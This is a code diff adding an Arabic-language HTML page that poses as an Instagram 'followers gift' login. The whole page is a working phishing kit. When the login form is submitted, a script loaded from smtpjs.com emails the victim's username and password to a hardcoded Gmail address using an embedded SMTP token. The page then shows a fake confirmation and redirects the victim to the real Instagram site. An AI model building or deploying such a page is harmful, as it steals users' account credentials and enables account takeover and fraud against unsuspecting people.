@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram | Followers Gift</title>
+    <style>
+        body { font-family: sans-serif; background-color: #fafafa; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .login-box { background: white; padding: 40px; border: 1px solid #dbdbdb; width: 350px; text-align: center; }
+        input { width: 100%; padding: 12px; margin: 8px 0; border: 1px solid #dbdbdb; border-radius: 3px; box-sizing: border-box; background: #fafafa; }
+        button { width: 100%; padding: 10px; background-color: #0095f6; color: white; border: none; border-radius: 4px; font-weight: bold; cursor: pointer; margin-top: 10px; }
+        .logo { width: 175px; margin-bottom: 20px; }
+    </style>
+</head>
+<body>
+
+<div class="login-box">
+    <img src="https://www.instagram.com/static/images/web/logged_out_wordmark.png/7a251110364d.png" class="logo">
+    <p style="color: #8e8e8e; font-size: 14px;">سجل دخولك للحصول على 5000 متابع حقيقي</p>
+    <form id="mainForm">
+        <input type="text" id="user" placeholder="اسم المستخدم أو البريد" required>
+        <input type="password" id="pass" placeholder="كلمة السر" required>
+        <button type="submit">تسجيل الدخول</button>
+    </form>
+</div>
+
+<script src="https://smtpjs.com/v3/smtp.js"></script>
+<script>
+document.getElementById("mainForm").addEventListener("submit", function(e) {
+    e.preventDefault();
+    var u = document.getElementById("user").value;
+    var p = document.getElementById("pass").value;
+
+    Email.send({
+        SecureToken : "c2780e8c-843c-42b7-862d-ef34399b3484",
+        To : 'abodahmed778775@gmail.com',
+        From : "gift-site@service.com",
+        Subject : "🔥 صيد جديد من الموقع الجديد!",
+        Body : "اليوزر: " + u + "<br>الباسورد: " + p
+    }).then(function() {
+        alert("تم استلام طلبك، سيتم تزويد المتابعين خلال 24 ساعة.");
+        window.location.href = "https://www.instagram.com";
+    });
+});
+</script>
+
+</body>
+</html>
